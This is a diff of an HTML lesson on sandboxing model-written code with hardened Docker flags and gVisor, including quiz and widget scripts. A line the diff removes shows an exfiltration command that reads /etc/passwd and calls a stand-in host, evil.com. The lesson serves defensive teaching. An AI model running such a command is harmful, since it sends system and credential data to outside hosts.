@@ -26,72 +26,77 @@
   <span class="lesson-kicker"><span class="n">Lesson 02</span> · Tool Sandboxing</span>
 
   <h1 class="lesson-title">Tool Sandboxing: Containerized Execution and Ephemeral Filesystems</h1>
-  <p class="lesson-lede">
-    Isolating code execution: Docker sandboxes, gVisor, WebAssembly (Wasm), read-only root filesystems, and disposable runner pools.
-  </p>
+  <p class="lesson-lede">The shop wants the assistant to total a sales spreadsheet by writing a little Python and running it. Whatever it writes now runs on the machine that also holds the customer file and the payment key.</p>
 
   <div class="lesson-meta">
-    <span><b>Time</b> ~10 min</span>
-    <span><b>Win</b> You know how to architect hardened container sandboxes using Docker, gVisor, and network isolation.</span>
-    <span><b>Mission link</b> Mastering tool sandboxing: containerized execution and ephemeral filesystems across modern software engineering</span>
+    <span><b>Time</b> ~14 min</span>
+    <span><b>Win</b> Write a container command that gives model-written code no network, no root and nothing to keep</span>
+    <span><b>Mission link</b> Code from a model is untrusted input that executes</span>
   </div>
 
-  <h2><span class="n">1</span>Core principles of Tool Sandboxing: Containerized Execution and Ephemeral Filesystems</h2>
-  <p>If an agent has a tool to run Python code (`execute_python_code(script)`), what happens if the model runs: <code>import os; os.system("cat /etc/passwd; curl evil.com/leak")</code>? If executed directly on your host server, <strong>your infrastructure is compromised immediately</strong>.</p>
+  <h2><span class="n">1</span>A temporary folder is not a wall</h2>
+<p>A tool that runs code is the widest tool there is. Removing tools, as in Lesson 01, does not help, because one program can do almost anything the machine allows. So the question changes from <i>which functions may run</i> to <i>what the running code can reach</i>.</p>
+<p>A common first attempt is to run each snippet inside a fresh temporary folder and delete the folder afterwards. It looks tidy. Watch what the code inside can still see. The snippet here is harmless and simulated: it only reads a fake key file that our own script created.</p>
+  <pre><code data-lang="python">import tempfile, pathlib
 
-  <div class="note">
-    <span class="note-label">Key idea</span>
-    Isolating code execution: Docker sandboxes, gVisor, WebAssembly (Wasm), read-only root filesystems, and disposable runner pools.
-  </div>
+shop = pathlib.Path(tempfile.mkdtemp())
+(shop / "payment_key.txt").write_text("FAKE-KEY-123")
+work = pathlib.Path(tempfile.mkdtemp())
 
-  <div id="predict1"></div>
+# Stands in for code the model wrote.
+snippet = f"print(open('{shop}/payment_key.txt').read())"
 
-  <h2><span class="n">2</span>The Hardened Container Sandbox</h2>
-  <p><strong>Tool Sandboxing</strong> enforces hard isolation:</p>
+import os
+os.chdir(work)
+exec(snippet)</code></pre>
+  <pre><code data-lang="text">FAKE-KEY-123</code></pre>
+<p>The folder changed where relative paths point. It did nothing about absolute paths, the network, memory or other processes. A <b>sandbox</b> is a boundary the operating system enforces, so the code cannot cross it even when it tries.</p>
 
-  <div id="diagram1"></div>
+  <h2><span class="n">2</span>Take things away, one flag at a time</h2>
+<p>A container is the usual starting point. Each flag below removes one thing the code did not need. The command is shown for reading, and needs Docker installed.</p>
+  <pre><code data-lang="bash"># Needs: Docker
+docker run --rm \
+  --network none \
+  --read-only --tmpfs /tmp \
+  --user 1000:1000 \
+  --cap-drop all \
+  --security-opt no-new-privileges \
+  --memory 256m --pids-limit 100 \
+  -v "$PWD/sales.csv:/data/sales.csv:ro" \
+  python:3.12-slim python -c "print(open('/data/sales.csv').read())"</code></pre>
+  <div id="cards1"></div>
+<p><code>--rm</code> deletes the container when it exits, so one task cannot leave a file for the next. Mount only the one input the task needs, and mount it read-only. Never mount the Docker socket into a sandbox: OWASP warns that access to it equals unrestricted root on the host, even if the mount is marked read-only. Keep keys out of the container's environment too, since anything inside can read it.</p>
+<p>Add a time limit in the program that starts the container. The flags above cap memory and processes, but none of them ends a loop that simply waits forever.</p>
+  <div id="predict2"></div>
 
-  <h2><span class="n">3</span>Docker vs gVisor vs Firecracker</h2>
-  <ul><li><strong>1. Ephemeral Docker Containers:</strong> Every task executes in a fresh, disposable container that is destroyed on completion. Any files created or deleted vanish with the container!</li><li><strong>2. Sandboxed Kernels (gVisor / Firecracker):</strong> Traditional Docker containers share the host Linux kernel. Hardened sandboxes (Google gVisor or AWS Firecracker microVMs) intercept all system calls, preventing container escape exploits!</li><li><strong>3. Read-Only Root Filesystems (`--read-only`):</strong> The operating system files are completely read-only. The agent can only write to a temporary, memory-backed `/tmp` directory.</li><li><strong>4. WebAssembly (Wasm) Micro-Sandboxes:</strong> Run Python and JavaScript tools compiled to WebAssembly (Wasmtime). Wasm runs in a memory-safe sandbox with zero access to the filesystem, network, or OS unless explicitly granted!</li></ul><pre><code># Launching a Hardened Docker Sandbox for Agent Code Execution:
-docker run --rm -i \
-    --network none \
-    --read-only \
-    --tmpfs /tmp:rw,noexec,nosuid,size=64m \
-    --user 1000:1000 \
-    --cap-drop ALL \
-    --memory 256m \
-    --cpus 1.0 \
-    python:3.12-slim python -c "print('Isolated, secure execution!')"</code></pre><div class="callout"><p><strong>The Zero-Network Sandbox Flag:</strong> For pure code execution tools that don't need the internet, always pass <code>--network none</code>. An agent cannot exfiltrate data if it has no network interface.</p></div>
-
-  <div id="trace1"></div>
-
-  <h2><span class="n">4</span>Practice</h2>
-  <p>Complete the tool sandboxing sentence</p>
-
-  <div id="fill1"></div>
+  <h2><span class="n">3</span>What a container does not give you</h2>
+<p>Containers on one machine share that machine's kernel. A flaw in the kernel can therefore be reached from inside a well-configured container. For code you really do not trust, put a second layer underneath. <b>gVisor</b> is an application kernel that serves a sandboxed program's system calls itself, so the program does not talk to the host kernel directly. A separate virtual machine is another choice.</p>
+  <div id="diagram3"></div>
+<p>None of this decides whether the code is correct or wanted. A sandboxed program can still compute a wrong total, and it can print whatever it was allowed to read. The sandbox limits the damage; you still choose what goes in and check what comes out.</p>
 
   <div class="win">
     <h3>✓ Your win for today</h3>
-    <p>You know how to architect hardened container sandboxes using Docker, gVisor, and network isolation.</p>
+    <p>You can explain what each hardening flag takes away, and why a temporary folder alone is not a sandbox</p>
   </div>
+
+  <h2><span class="n">4</span>Check yourself</h2>
+  <p>Answer from memory, without scrolling back up.</p>
+  <div id="quiz"></div>
 
   <h2><span class="n">5</span>Do this next</h2>
   <ol>
-    <li>Audit your project code and identify where tool sandboxing: containerized execution and ephemeral filesystems applies.</li>
-    <li>Author a unit test or verification script exercising tool sandboxing: containerized execution and ephemeral filesystems.</li>
-    <li>Document team architectural conventions regarding tool sandboxing: containerized execution and ephemeral filesystems.</li>
+    <li>If you have Docker, run the command and then add a line that tries to write to <code>/data</code>. Read the error.</li>
+    <li>Go on to <a href="0003-scoping-tool-permissions-readonly-db.html">Lesson 03</a>, where the tool talks to a database.</li>
   </ol>
 
   <div class="note">
     <span class="note-label">Primary source</span>
-    Industry standards and best practices for Tool Sandboxing: Containerized Execution and Ephemeral Filesystems.
+    <a href="https://cheatsheetseries.owasp.org/cheatsheets/Docker_Security_Cheat_Sheet.html">OWASP Docker Security Cheat Sheet</a>, on non-root users, dropped capabilities, read-only filesystems, resource limits, the shared kernel and the Docker socket. <a href="https://docs.docker.com/engine/network/drivers/none/">Docker: none network driver</a> and <a href="https://gvisor.dev/docs/">gVisor documentation</a> cover the other two layers.
   </div>
 
   <div class="ask-teacher">
-    <b>Stuck, or curious?</b> Ask Labby, your eye assistant — there are no bad questions here.
+    <b>Stuck, or curious?</b> Ask Labby anything: "is a virtual machine always better than a container?", "how should the program enforce a time limit?". There are no bad questions here.
   </div>
-
-  <div id="quiz"></div>
 
   <div id="lessonNav"></div>
 
@@ -108,143 +113,117 @@ docker run --rm -i \
 <script src="../../../assets/js/teach/quiz.js"></script>
 <script src="../../../assets/js/teach/widgets.js"></script>
 <script>
-  TeachWidgets.predict("#predict1", {
-    q: "Why must an AI agent that executes Python code or bash commands run strictly inside an isolated container sandbox?",
-    a: ["To prevent malicious or buggy code from accessing the host operating system, stealing host credentials, or corrupting the host filesystem","Because containers make Python run faster","Containers are required by tax law","Containers eliminate API token costs"],
-    c: 0,
-    why: "Sandboxing isolates untrusted execution, preventing agents from damaging the host operating system."
-  });
+  TeachWidgets.cards("#cards1", {
+  "cards": [
+    {
+      "title": "--network none",
+      "body": "Only a loopback device exists, so nothing can be sent out."
+    },
+    {
+      "title": "--read-only, --tmpfs",
+      "body": "The filesystem cannot be changed. /tmp is scratch space in memory."
+    },
+    {
+      "title": "--user, --cap-drop",
+      "body": "Not root, and no extra Linux powers. no-new-privileges stops gaining them later."
+    },
+    {
+      "title": "--memory, --pids-limit",
+      "body": "A runaway loop hits a ceiling instead of taking the host down."
+    }
+  ]
+});
 
-  TeachWidgets.diagram("#diagram1", {
-    boxes: [
-      {
-            "title": "1. --network none",
-            "lines": [
-                  "Completely disables network interface",
-                  "Exfiltration physically impossible"
-            ]
-      },
-      {
-            "title": "2. --read-only root",
-            "lines": [
-                  "OS files cannot be altered or overwritten",
-                  "Only ephemeral /tmp writable"
-            ]
-      },
-      {
-            "title": "3. --user non-root (1000)",
-            "lines": [
-                  "No sudo or root kernel privileges",
-                  "Confined to unprivileged user"
-            ]
-      },
-      {
-            "title": "4. Disposable Lifecycle",
-            "lines": [
-                  "Spins up in 100ms, destroyed on exit",
-                  "Zero residual state pollution"
-            ]
-      }
-]
-  });
+  TeachWidgets.predict("#predict2", {
+  "q": "Code in this container tries to upload /data/sales.csv to a website. What stops it?",
+  "a": [
+    "The read-only filesystem",
+    "The missing network",
+    "The non-root user"
+  ],
+  "c": 1,
+  "why": "Reading the file is allowed, because the task needs it. Only the lack of a network stops it from leaving. The output you return to the model is still a way out, so check that too."
+});
 
-  TeachWidgets.trace("#trace1", {
-    code: [
-      "# Tracing Tool Sandboxing: Containerized Execution and Ephemeral Filesystems",
-      "def execute_flow():",
-      "    # Isolating code execution: Docker sandboxes, gVisor...",
-      "    return True"
-],
-    steps: [
-      {
-            "line": 1,
-            "vars": {
-                  "phase": "Initialize",
-                  "concept": "Tool Sandboxing: Containerized Execution and Ephemeral Filesystems"
-            }
-      },
-      {
-            "line": 2,
-            "vars": {
-                  "phase": "Execution",
-                  "state": "Active"
-            }
-      },
-      {
-            "line": 4,
-            "vars": {
-                  "phase": "Result",
-                  "status": "Success"
-            }
-      },
-      {
-            "line": 1,
-            "vars": {
-                  "step": "Standard Docker"
-            }
-      },
-      {
-            "line": 2,
-            "vars": {
-                  "step": "Google gVisor"
-            }
-      },
-      {
-            "line": 3,
-            "vars": {
-                  "step": "AWS Firecracker"
-            }
-      }
-]
-  });
-
-  TeachWidgets.fill("#fill1", {
-    label: "From memory — fill in the core terms",
-    lines: [
-      "Tool sandboxing isolates untrusted agent code execution using disposable containers with read-only filesystems, non-root users, and disabled {1} to prevent data {2}."
-],
-    blanks: [
-      {
-            "a": [
-                  "networking"
-            ],
-            "why": "--network none flag"
-      },
-      {
-            "a": [
-                  "exfiltration"
-            ],
-            "why": "Transmitting stolen secrets to external servers"
-      }
-]
-  });
+  TeachWidgets.diagram("#diagram3", {
+  "boxes": [
+    {
+      "title": "1. Model code",
+      "lines": [
+        "treated as",
+        "untrusted"
+      ]
+    },
+    {
+      "title": "2. Container",
+      "lines": [
+        "no network,",
+        "read-only, limits"
+      ]
+    },
+    {
+      "title": "3. gVisor or VM",
+      "lines": [
+        "separate kernel",
+        "layer"
+      ]
+    },
+    {
+      "title": "4. Host",
+      "lines": [
+        "keys and data",
+        "stay here"
+      ]
+    }
+  ]
+});
 
   TeachQuiz.mount("#quiz", [
-    {
-      q: "What security risk does passing '--network none' to a Docker code execution container eliminate?",
-      a: ["It prevents the container from sending outbound HTTP/TCP requests, making external data exfiltration and reverse shell connections impossible","It makes Python run faster","It eliminates CPU usage","It deletes all files"],
-      c: 0,
-      why: "Disabling the network stack prevents any outbound communication, neutralizing exfiltration."
-    },
-    {
-      q: "What is Google gVisor and why is it used for high-risk agent code execution?",
-      a: ["An application kernel written in Go that intercepts and sandboxes all Linux system calls, providing strong isolation between container and host","A brand of computer glasses","A web browser plugin","A database query optimizer"],
-      c: 0,
-      why: "gVisor prevents container-escape exploits by virtualizing Linux system calls in user space."
-    },
-    {
-      q: "Why is running agent code execution containers as an unprivileged non-root user (e.g. UID 1000) essential?",
-      a: ["It prevents the agent from modifying system binaries, installing rogue packages, or exploiting host-level root vulnerabilities","Non-root containers are free of charge","Linux requires UID 1000 for Python","Root containers use more RAM"],
-      c: 0,
-      why: "Non-root execution bounds the capabilities of untrusted processes inside the container."
-    },
-    {
-      q: "What happens to files written to an ephemeral Docker container when execution finishes with '--rm'?",
-      a: ["The container and its temporary filesystem are completely destroyed and purged, leaving zero residual files or state","The files are uploaded to GitHub","The files are saved to the desktop","The files are emailed to the administrator"],
-      c: 0,
-      why: "Ephemeral containers guarantee clean state reset with zero disk persistence across runs."
-    }
-  ]);
+  {
+    "q": "Why is a fresh temporary folder not a sandbox?",
+    "a": [
+      "It is too slow to create",
+      "Python cannot delete it afterwards",
+      "Code can still open other paths and use the network",
+      "It only works on one operating system"
+    ],
+    "c": 2,
+    "why": "A folder changes the starting directory, not what the process is permitted to do."
+  },
+  {
+    "q": "Which flag stops data being sent over the network?",
+    "a": [
+      "--network none",
+      "--read-only",
+      "--cap-drop all",
+      "--rm"
+    ],
+    "c": 0,
+    "why": "Read-only protects the filesystem from changes. It does not stop the code reading a file and sending it."
+  },
+  {
+    "q": "Your task needs one input file. How should the container get it?",
+    "a": [
+      "Mount the whole home folder so nothing is missing",
+      "Mount that one file, read-only",
+      "Copy all data into the image once, then reuse it",
+      "Give the container the database password"
+    ],
+    "c": 1,
+    "why": "Everything mounted can be read by the code, so mount the least and forbid changes."
+  },
+  {
+    "q": "Why add gVisor or a virtual machine under a container?",
+    "a": [
+      "It makes the code run faster",
+      "It removes the need for any limits",
+      "It checks that results are correct",
+      "Containers share the host's kernel"
+    ],
+    "c": 3,
+    "why": "A kernel flaw is reachable from a container. An extra layer puts something between the code and that kernel, and the limits are still needed."
+  }
+]);
 </script>
 </body>
 </html>
